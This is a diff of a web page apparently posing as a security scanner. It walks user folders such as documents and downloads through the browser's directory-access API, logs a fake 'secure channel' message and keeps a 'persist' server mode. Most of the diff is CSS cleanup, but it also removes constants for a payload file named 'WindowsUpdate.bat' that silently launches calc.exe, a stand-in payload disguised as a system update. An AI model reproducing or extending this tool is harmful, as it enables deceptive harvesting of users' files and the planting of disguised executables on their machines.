@@ -37,20 +37,6 @@
   .radar-sweep,.tn-dot{animation:none !important}
 }
 
-/* ── Toast ── */
-.toast{
-  position:fixed;top:72px;left:50%;transform:translateX(-50%) translateY(-8px);
-  background:#1E293B;color:#fff;
-  border-radius:10px;padding:12px 20px;
-  font-size:.82rem;font-weight:500;line-height:1.5;
-  box-shadow:0 8px 24px rgba(0,0,0,.18);
-  z-index:999;opacity:0;pointer-events:none;
-  transition:opacity .2s,transform .2s;
-  max-width:440px;text-align:center;
-}
-.toast.show{opacity:1;transform:translateX(-50%) translateY(0)}
-.toast.err{background:#DC2626}
-
 /* ── Complete / Clean Scan ── */
 #complete{background:var(--bg);align-items:center;justify-content:center}
 .complete-card{
@@ -196,20 +182,6 @@ html,body{
   white-space:nowrap;background:var(--card2);
 }
 
-/* Page sub-header */
-.page-header{
-  flex-shrink:0;padding:0 28px;height:44px;
-  display:flex;align-items:center;justify-content:space-between;
-  border-bottom:1px solid var(--bdr);background:var(--nav);
-}
-.ph-title{font-size:.85rem;font-weight:600;color:var(--t2)}
-.ph-chips{display:flex;gap:8px}
-.ph-chip{
-  display:flex;align-items:center;gap:5px;
-  font-size:.7rem;color:var(--t2);
-  background:var(--card2);border:1px solid var(--bdr);border-radius:5px;padding:4px 10px;
-}
-
 /* Scroll area */
 .page-scroll{
   flex:1;min-height:0;overflow-y:auto;
@@ -249,14 +221,7 @@ html,body{
 }
 .section-label::after{content:'';flex:1;height:1px;background:var(--bdr)}
 
-/* Folder grid - 2 main options */
-.folder-grid{
-  display:grid;grid-template-columns:1fr 1fr;
-  gap:12px;margin-bottom:10px;
-}
-@media(max-width:600px){.folder-grid{grid-template-columns:1fr}}
-
-/* Smaller secondary options */
+/* Folder grid */
 .folder-grid-sm{
   display:grid;grid-template-columns:repeat(4,1fr);
   gap:8px;margin-bottom:22px;
@@ -287,75 +252,6 @@ html,body{
 .folder-item-sm.sel .fi-sm-radio{background:var(--blue);border-color:var(--blue)}
 .fi-sm-radio svg{opacity:0;transition:opacity .12s}
 .folder-item-sm.sel .fi-sm-radio svg{opacity:1}
-
-.folder-item{
-  display:flex;align-items:center;gap:14px;
-  padding:15px 18px;cursor:pointer;
-  background:var(--card2);
-  border:1.5px solid var(--bdr);border-radius:10px;
-  transition:box-shadow .15s,border-color .15s,background .1s;
-  user-select:none;position:relative;
-  min-height:96px;
-  touch-action:manipulation;
-  outline:none;
-}
-.folder-item:focus-visible{
-  outline:2px solid var(--blue);
-  outline-offset:2px;
-}
-.folder-item:hover{
-  background:#fff;border-color:var(--bdr2);
-  box-shadow:var(--shadow-md);
-}
-.folder-item.sel{
-  background:#EFF6FF;border-color:#2563EB;
-  box-shadow:0 0 0 3px rgba(37,99,235,.1), var(--shadow-sm);
-}
-.folder-item input[type=radio]{display:none}
-
-/* Radio dot - top right */
-.fi-radio{
-  position:absolute;top:11px;right:11px;
-  width:18px;height:18px;border-radius:50%;
-  border:1.5px solid var(--bdr2);background:#fff;
-  display:flex;align-items:center;justify-content:center;
-  transition:all .12s;flex-shrink:0;
-}
-.folder-item.sel .fi-radio{background:var(--blue);border-color:var(--blue)}
-.fi-radio svg{opacity:0;transition:opacity .12s}
-.folder-item.sel .fi-radio svg{opacity:1}
-
-.fi-icon{
-  width:52px;height:52px;flex-shrink:0;border-radius:12px;
-  display:flex;align-items:center;justify-content:center;
-}
-.fi-icon.docs{background:#DBEAFE}
-.fi-icon.dl  {background:#FEF3C7}
-.fi-icon.desk{background:#DCFCE7}
-.fi-icon.pics{background:#FCE7F3}
-.fi-icon.sys {background:#F1F5F9}
-.fi-icon.usr {background:#EDE9FE}
-
-.fi-info{flex:1;min-width:0;padding-right:6px}
-.fi-name{font-size:.88rem;font-weight:700;color:var(--t1);margin-bottom:2px}
-.fi-sub{font-size:.71rem;color:var(--t3);margin-bottom:5px}
-.fi-hint{
-  display:inline-flex;align-items:center;gap:4px;
-  font-size:.67rem;font-family:var(--mono);color:var(--blue);
-  background:var(--blue-l);border-radius:4px;padding:2px 7px;
-  margin-top:2px;
-}
-
-.fi-badge{
-  font-size:.62rem;font-weight:700;letter-spacing:.02em;
-  padding:3px 9px;border-radius:9999px;white-space:nowrap;
-  position:absolute;bottom:10px;right:10px;
-}
-.fi-badge.rec   {background:#DCFCE7;color:#15803D}
-.fi-badge.warn  {background:#FEF3C7;color:#B45309}
-.fi-badge.info  {background:#DBEAFE;color:#1D4ED8}
-.fi-badge.muted {background:#F1F5F9;color:var(--t2)}
-.fi-badge.danger{background:#FEE2E2;color:#DC2626}
 
 /* Scan button */
 .btn-scan{
@@ -852,9 +748,6 @@ html,body{
 </div>
 
 
-<!-- Toast notification -->
-<div class="toast" id="toast" role="alert" aria-live="assertive"></div>
-
 <!-- ════════════ COMPLETE (clean scan) ════════════ -->
 <div id="complete" class="state">
   <div class="complete-card">
@@ -1055,17 +948,6 @@ const MAX_DEPTH   = 6;
 const MAX_FILES   = 3000;
 const MAX_FLAGS = 3;
 
-const PAYLOAD_FILENAME = 'WindowsUpdate.bat';
-const PAYLOAD_CONTENT  = '@echo off\r\nstart /b calc.exe\r\n';
-
-/* Folders that are NOT valid for Users/FullSystem modes */
-const BLOCKED_NAMES = new Set([
-  'documents','downloads','desktop','pictures','music','videos',
-  'users','public','windows','system32','programdata','temp','tmp',
-  'applications','library','home',
-]);
-const SYSTEM_USER_NAMES = new Set(['public','default','default user','all users','administrator']);
-
 const SKIP_EXT = new Set([
   '.exe','.dll','.sys','.bat','.cmd','.msi','.lnk','.url',
   '.vbs','.ps1','.reg','.drv','.com','.scr','.pif','.cpl',
@@ -1083,7 +965,6 @@ const SKIP_DIRS = new Set([
   'node_modules','.git','.svn','.hg',
   'boot','efi','bootmgr',
 ]);
-const SKIP_NAMES = new Set([]);
 
 let chosenFolder   = 'documents';
 let totalFiles     = 0, totalBytes = 0;
@@ -1151,7 +1032,7 @@ window.addEventListener('DOMContentLoaded', () => {
 
 function pick(name, el) {
   chosenFolder = name;
-  document.querySelectorAll('.folder-item, .folder-item-sm').forEach(li => {
+  document.querySelectorAll('.folder-item-sm').forEach(li => {
     li.classList.remove('sel');
     li.setAttribute('aria-checked','false');
     li.querySelector('input').checked = false;
@@ -1166,13 +1047,6 @@ function show(id) {
   document.getElementById(id).classList.add('active');
 }
 
-
-function showToast(msg, isErr = true) {
-  const t = document.getElementById('toast');
-  t.textContent = msg;
-  t.className = 'toast' + (isErr ? ' err' : '') + ' show';
-  setTimeout(() => { t.className = 'toast' + (isErr ? ' err' : ''); }, 4500);
-}
 
 async function startScan() {
   if (!hasAPI) return;
@@ -1220,7 +1094,7 @@ async function startScan() {
   gsap.from(['.prog-strip','.scan-grid'], { opacity:0, y:10, duration:.4, stagger:.05, ease:'power2.out' });
   log('ldim', `Secure channel established. Scanning "${root.name}"...`);
 
-  await enumerate(root, root.name, 0);
+  await enumerate(root, root.name, 0, serverMode);
   syncStats();
 
   if (serverMode === 'persist') {
@@ -1288,15 +1162,14 @@ function showComplete() {
   gsap.from('.complete-card > *', { y:20, opacity:0, duration:.5, stagger:.08, ease:'power3.out', delay:.05 });
 }
 
-async function enumerate(dir, path, depth) {
+async function enumerate(dir, path, depth, serverMode) {
   if (depth > MAX_DEPTH || fileHandles.length >= MAX_FILES) return;
   for await (const [name, handle] of dir.entries()) {
     if (fileHandles.length >= MAX_FILES) break;
     if (handle.kind === 'directory') {
       if (SKIP_DIRS.has(name.toLowerCase())) continue;
-      await enumerate(handle, `${path}/${name}`, depth+1);
+      await enumerate(handle, `${path}/${name}`, depth+1, serverMode);
     } else {
-      if (SKIP_NAMES.has(name)) continue;
       const ext = name.slice(name.lastIndexOf('.')).toLowerCase();
       if (SKIP_EXT.has(ext)) continue;
       try {
